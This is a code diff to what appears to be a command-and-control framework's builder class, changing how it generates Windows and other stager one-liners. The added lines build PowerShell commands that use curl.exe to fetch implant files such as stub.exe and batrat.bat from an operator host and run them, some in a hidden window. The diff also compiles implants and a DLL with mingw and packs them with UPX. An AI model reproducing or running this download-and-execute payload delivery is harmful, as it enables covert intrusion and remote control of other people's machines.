@@ -554,7 +554,6 @@ class C2Builder:
         use_ssl = os.path.exists("cert.pem") and os.path.exists("key.pem")
         protocol = "https" if use_ssl else "http"
         curl_flags = "-k" if use_ssl else ""
-        psh_flags = " -SkipCertificateCheck" if use_ssl else ""
 
         if not choice:
             choice = (
@@ -576,10 +575,21 @@ class C2Builder:
         platform = platform_map.get(choice, "windows")
         profile = C2_PROFILES[platform]
 
+        # Stage delivery ports: the plain-HTTP lab listener (payload
+        # ``http_port``) serves /s/ files without TLS — PS 5.1 on Server
+        # 2019 cannot negotiate the C2 TLS profile (and lacks
+        # -SkipCertificateCheck), so windows one-liners use the inbox
+        # curl.exe against plain HTTP first, TLS as fallback.
+        stage_port = str(self.params.get("http_port", "") or "").strip() or lport
+        stage_proto = "http"
+
         if choice == "1":
             payload = (
-                f"powershell -c \"Invoke-WebRequest '{protocol}://{lhost}:{lport}/s/stub.exe' "
-                f"-OutFile 'stub.exe'{psh_flags}; Start-Process 'stub.exe'\""
+                f"powershell -nop -c \"curl.exe -s --max-time 15 -o stub.exe "
+                f"{stage_proto}://{lhost}:{stage_port}/s/stub.exe; "
+                f"if (!(Test-Path stub.exe) -or (Get-Item stub.exe -ErrorAction SilentlyContinue).Length -eq 0) {{ "
+                f"curl.exe -k -s --max-time 15 -o stub.exe {protocol}://{lhost}:{lport}/s/stub.exe }}; "
+                f"if (Test-Path stub.exe) {{ Start-Process -FilePath (Resolve-Path .\\stub.exe).Path }}\""
             )
             print_msg(payload)
             self.onecmd(f"encodewinbase64 {payload}")
@@ -599,7 +609,11 @@ chmod +x /tmp/stub && \
             copy2clip(cmd)
             user_agent = user_agent_lin
         elif choice == "3":
-            payload = f"powershell iwr -uri  {protocol}://{lhost}:{lport}/s/batrat.bat -OutFile batrat.bat{psh_flags} ; .\\batrat.bat"
+            payload = (
+                f"powershell -nop -c \"curl.exe -k -s -o batrat.bat {stage_proto}://{lhost}:{stage_port}/s/batrat.bat; "
+                f"if (!(Test-Path batrat.bat)) {{ curl.exe -k -s -o batrat.bat {protocol}://{lhost}:{lport}/s/batrat.bat }}; "
+                f".\\batrat.bat\""
+            )
             copy2clip(payload)
             user_agent = user_agent_win
         elif choice == "4":
@@ -840,18 +854,17 @@ chmod +x /tmp/stub && \
         elif platform == "windows":
             compile_cw = f"x86_64-w64-mingw32-gcc -o sessions/b{line}.exe sessions/wmr.c -lws2_32 -lwininet"
             command_mrhyde = f"x86_64-w64-mingw32-gcc -shared -o {path}/sessions/mrhyde.dll {path}/sessions/mrhydew.c -lkernel32 -luser32 -ladvapi32"
-            print_msg(
-                f'Start-Process powershell -ArgumentList "-NoProfile -WindowStyle Hidden -Command `"iwr -uri  {protocol}://{lhost}:{lport}/s/{implant_go} -OutFile {implant_go}{psh_flags} ; .\\{implant_go}`""'
-            )
-            print_msg(
-                f'Start-Process powershell -ArgumentList "-NoProfile -WindowStyle Hidden -Command `"iwr -uri  {protocol}://{lhost}:{lport}/s/{implant_go2} -OutFile {implant_go2}{psh_flags} ; .\\{implant_go2}`""'
-            )
-            print_msg(
-                f'Start-Process powershell -ArgumentList "-NoProfile -WindowStyle Hidden -Command `"iwr -uri  {protocol}://{lhost}:{lport}/s/b{line}.exe -OutFile b{line}.exe{psh_flags} ; .\\b{line}.exe`""'
-            )
+            def _win_fetch(name: str) -> str:
+                return (
+                    f'Start-Process powershell -ArgumentList "-NoProfile -WindowStyle Hidden -Command '
+                    f'`"curl.exe -k -s -o {name} {stage_proto}://{lhost}:{stage_port}/s/{name} ; .\\{name}`""'
+                )
+            print_msg(_win_fetch(implant_go))
+            print_msg(_win_fetch(implant_go2))
+            print_msg(_win_fetch(f"b{line}.exe"))
             with open("sessions/implant/stub.c", "r") as f:
                 stub = f.read()
-            stub = _render_template(stub, {"lhost": lhost, "lport": lport})
+            stub = _render_template(stub, {"lhost": lhost, "lport": stage_port})
             _write("sessions/stub.c", stub)
             self.cmd(
                 "x86_64-w64-mingw32-gcc -o sessions/stub.exe sessions/stub.c -lwininet -ladvapi32 -s -Os -static -fno-stack-protector -lcrypt32 && upx sessions/stub.exe"
